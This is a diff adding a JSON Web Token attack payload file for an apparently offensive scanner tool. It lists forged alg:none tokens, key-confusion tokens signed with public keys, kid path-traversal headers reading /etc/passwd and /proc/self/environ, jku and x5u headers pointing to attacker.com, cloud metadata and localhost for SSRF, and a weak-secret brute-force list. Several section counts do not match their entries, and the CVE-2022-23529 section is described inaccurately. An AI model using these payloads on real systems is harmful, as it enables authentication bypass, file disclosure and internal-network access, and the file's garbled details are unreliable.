@@ -1,0 +1,80 @@
+# ======================================================
+# JWT Payloads - JSON Web Token Attack Library
+# Description: Algorithm confusion, kid injection, jku, x5u, empty secret, CVE exploits, weak HMAC secrets
+# Count: 45 payloads
+# Usage: qaher -target URL -payload payloads/jwt.txt -type jwt
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: header.payload.signature|attack_type|description|severity
+
+# ========== Algorithm Confusion (10) ==========
+#alg:none - no signature
+eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwicm9sZSI6ImFkbWluIiwiaWF0IjoxNTE2MjM5MDIyfQ.|alg_none|none_algorithm|critical
+eyJhbGciOiJOb25FIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwicm9sZSI6ImFkbWluIn0.|alg_none|none_case|critical
+eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4ifQ.|alg_none|none_standard|critical
+eyJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9.|alg_none|none_compact|critical
+
+#alg:HS256 with RSA public key (symmetric confusion)
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwicm9sZSI6ImFkbWluIiwiaWF0IjoxNTE2MjM5MDIyfQ.<use_public_key_as_hmac_secret>|alg_confusion|hs256_rsa_key|critical
+eyJhbGciOiJIUzI1NiJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4ifQ.<sign_with_public_key>|alg_confusion|hs256_public_key|critical
+eyJhbGciOiJIUzI1NiJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjB9.<empty_key_signature>|alg_confusion|hs256_empty|critical
+
+#alg:RS256 but sign with HS256 using known public key
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4ifQ.<hmac_with_public>|alg_confusion|hmac_sign|critical
+
+#alg:NONE in different formats
+eyJ0eXAiOiJKV1QiLCJhbGciOiJOT05FIn0.eyJ1c2VyIjoiYWRtaW4ifQ.|alg_none|none_uppercase|critical
+eyJhbGciOiJOT05FIn0.eyJyb2xlIjoiYWRtaW4ifQ.|alg_none|none_upper_compact|critical
+
+# ========== Kid Injection (5) ==========
+#kid: path traversal
+{"kid":"../../etc/passwd","alg":"HS256","typ":"JWT"}|kid_injection|path_traversal|critical
+{"kid":"/proc/self/environ","alg":"HS256","typ":"JWT"}|kid_injection|proc_environ|critical
+{"kid":"/etc/passwd","alg":"none","typ":"JWT"}|kid_injection|passwd_none|critical
+{"kid":"__process","alg":"HS256","typ":"JWT"}|kid_injection|node_process|critical
+{"kid":"file:///etc/passwd","alg":"HS256","typ":"JWT"}|kid_injection|file_protocol|critical
+
+# ========== JKU Injection (5) ==========
+#jku: JWK Set URL pointing to attacker's server
+{"jku":"http://attacker.com/jwks.json","alg":"RS256","typ":"JWT"}|jku_injection|attacker_jwks|critical
+{"jku":"https://attacker.com/keys.json","alg":"RS256","typ":"JWT"}|jku_injection|attacker_https|critical
+{"jku":"http://169.254.169.254/jwks.json","alg":"RS256","typ":"JWT"}|jku_injection|metadata_ssrf|critical
+{"jku":"http://127.0.0.1:8080/jwks.json","alg":"RS256","typ":"JWT"}|jku_injection|localhost_ssrf|critical
+{"jku":"http://internal.service.local/jwks.json","alg":"RS256","typ":"JWT"}|jku_injection|internal_ssrf|critical
+
+# ========== x5u/x5c Injection (5) ==========
+{"x5u":"http://attacker.com/cert.pem","alg":"RS256","typ":"JWT"}|x5u_injection|attacker_cert|critical
+{"x5u":"http://169.254.169.254/cert","alg":"RS256","typ":"JWT"}|x5u_injection|metadata_cert|critical
+{"x5c":["MIIDQjCCAiqgAwIBAgIGATz/F8X7MA0GCSqGSIb3DQEBBQUAMIGLMQswCQYDVQQGEwJVUzETMBEGA1UECBMKQ2FsaWZvcm5pYTEWMBQGA1UEBxMNU2FuIEZyYW5jaXNjbzEPMA0GA1UEChMGUGl2b3RhbDEQMA4GA1UECxMHQ29udGFpbnMxEjAQBgNVBAMTCWhhY2tlci5pbzEYMBYGCSqGSIb3DQEJARYJYWRtaW5Aa3VuLmRlMB4XDTE4MDMxMzE5NDUwNloXDTE4MDQxMjE5NDUwNlowgYsxCzAJBgNVBAYTAlVTMRMwEQYDVQQIEwpDYWxpZm9ybmlhMRYwFAYDVQQHEw1TYW4gRnJhbmNpc2NvMQ8wDQYDVQQKEwZQaXZvdGFsMRAwDgYDVQQLEwdDb250YWluczESMBAGA1UEAxMJaGFja2VyLmlvMRgwFgYJKoZIhvcNAQkBFglhZG1pbkBrdW4uZGUwggEiMA0GCSqGSIb3DQEBAQUAA4IBDwAwggEKAoIBAQC4zYOKmDO+zOqcPX1YjXLBsF6DUUl8IvgT2M34Qj2ELhBc6RHYOkLneB4RPaWRrR6OBERiKFE3MFgEVOoZgWrPmCRw2DBjghNjLvyb4RNB0OCURhJcQJ20OqCz5UIMUO5LGIs3l7H3/yPVdOdRTIAF8f8TzBwbs7BhCqRgzK3WhjWmB4UT9n3WsnsMX3ShY5tlB5UBY8WU7SWSvAFioitCqYffFJxnfn/XFCq6KTDfWUNxQqkXOA2g0vQUFIFhqLMQEXV2f6PCGrYVNCR1CD5sax0JjZRfYs2kQPCr5Aog//HuYvBq8Sz/PLY1xshAv8QjWQjZ42UQOEG+faOG3QehAgMBAAGjITAfMB0GA1UdDgQWBBSI52GtgAGyWPTCmT4pB5b56sOwmDANBgkqhkiG9w0BAQUFAAOCAQEAfiQY00gHAmjGqlusBf3kaOwP4tFHhQjI5IUYPjmOnz5NdWzGdIrn5gSQhx3Y/lFNdTtW1/z3Yj0rUzU+mRfb6i5YpFR2S0spyNJx/GXyeRR1S0VHJkWN5akMOK17FJMClnIn9P+Kqid0ENZGP18sLWhCYmTym3bJ7rCpEFU8OyeHqJSZ+FwkI4OVrYEmwq7SW2X6aKQ2GqEDD4mZ4W9B4lBHTFDfVBp5vRqF6Dxu3FGjSMJhL4Rf4NymzLMWQ6ZRRWLKjCEEQ0wJwFPL3KHGgqG/oND5D0mJQCE78J4K4AFrKLmjP2E4Tg47SUZzHbK8M7rL1bBCpBzjCLkI71BSQ=="],"alg":"RS256","typ":"JWT"}|x5c_injection|embedded_cert|critical
+{"x5u":"http://127.0.0.1:6379/cert","alg":"RS256","typ":"JWT"}|x5u_injection|redis_ssrf|critical
+
+# ========== Empty Secret (5) ==========
+#HMAC with empty/weak secret
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwicm9sZSI6ImFkbWluIn0.<empty_secret_signature>|empty_secret|hmac_empty|critical
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwicm9sZSI6ImFkbWluIn0.<null_secret_signature>|empty_secret|hmac_null|critical
+eyJhbGciOiJIUzI1NiJ9.eyJyb2xlIjoiYWRtaW4ifQ.<weak_secret_signature>|empty_secret|weak_secret|critical
+#Secret: "secret"
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwicm9sZSI6ImFkbWluIiwiaWF0IjoxNTE2MjM5MDIyfQ.Xr6YF8JwPQ0m7P7s5KQqMxGJ6xKQZ6Q5xj0KxYJxZ7E|empty_secret|hmac_secret|critical
+
+# ========== CVE-2022-23529 / Algorithm Confusion Marshal/Unmarshal (5) ==========
+#json.Marshal/json.Unmarshal confusion with HMAC key
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVDIifQ.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwicm9sZSI6ImFkbWluIn0.<hmac_payload>|cve_2022_23529|marshal_hmac|critical
+{"alg":"RS256","typ":"JWT","kid":"../../../../../dev/null"}|cve_2022_23529|null_kid|critical
+{"alg":"HS256","typ":"JWT","jwk":{"kty":"oct","k":"<base64_public_key>"}}|cve_2022_23529|embedded_jwk|critical
+{"alg":"HS256","typ":"JWT","jwk":{"kty":"RSA","n":"<public_modulus>","e":"AQAB"}}|cve_2022_23529|jwk_confusion|critical
+{"alg":"RS256","typ":"JWT","jku":"http://attacker.com/jwk.json"}|cve_2022_23529|jku_jwk_confusion|critical
+
+# ========== Weak HMAC Secret (5) ==========
+#Common weak secrets for HMAC brute force
+secret|weak_secret|common_weak|high
+key|weak_secret|common_key|high
+password|weak_secret|common_password|high
+123456|weak_secret|common_numbers|high
+changeme|weak_secret|common_change|high
+
+# ========== Additional (5) ==========
+{"alg":"jku","typ":"JWT","jku":"https://www.googleapis.com/oauth2/v3/certs"}|jku_google|google_certs|high
+{"alg":"none","typ":"JWT","kid":"../../../../dev/null"}|kid_null|dev_null_bypass|critical
+{"alg":"HS256","typ":"JWT","kid":"/dev/null"}|kid_dev|dev_null_hmac|critical
+{"alg":"RS256","typ":"JWT","sub":"admin","iat":1516239022}|rs256_admin|admin_claim|high
+{"alg":"HS256","typ":"JWT","sub":"admin","role":"admin","iat":1}|hs256_admin|admin_early_iat|high
